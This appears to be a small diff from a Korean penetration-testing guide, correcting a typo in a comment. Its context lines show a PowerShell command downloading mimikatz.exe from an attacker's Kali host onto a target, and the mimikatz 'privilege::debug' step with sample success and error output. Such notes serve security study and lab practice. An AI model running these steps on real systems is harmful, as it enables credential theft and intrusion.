@@ -61,7 +61,7 @@ Invoke-WebRequest -Uri 'http://<칼리IP>:8000/mimikatz.exe' -OutFile 'C:\Temp\m
 ```
 
 ```bash
-# 권환 활성화
+# 권한 활성화
 privilege::debug 
 # -> Privilege '20' OK  (성공)
 # -> ERROR kuhl_m_privilege_simple ; RtlAdjustPrivilege (20) c0000061 (실패 -> 관리자 권한 부족)
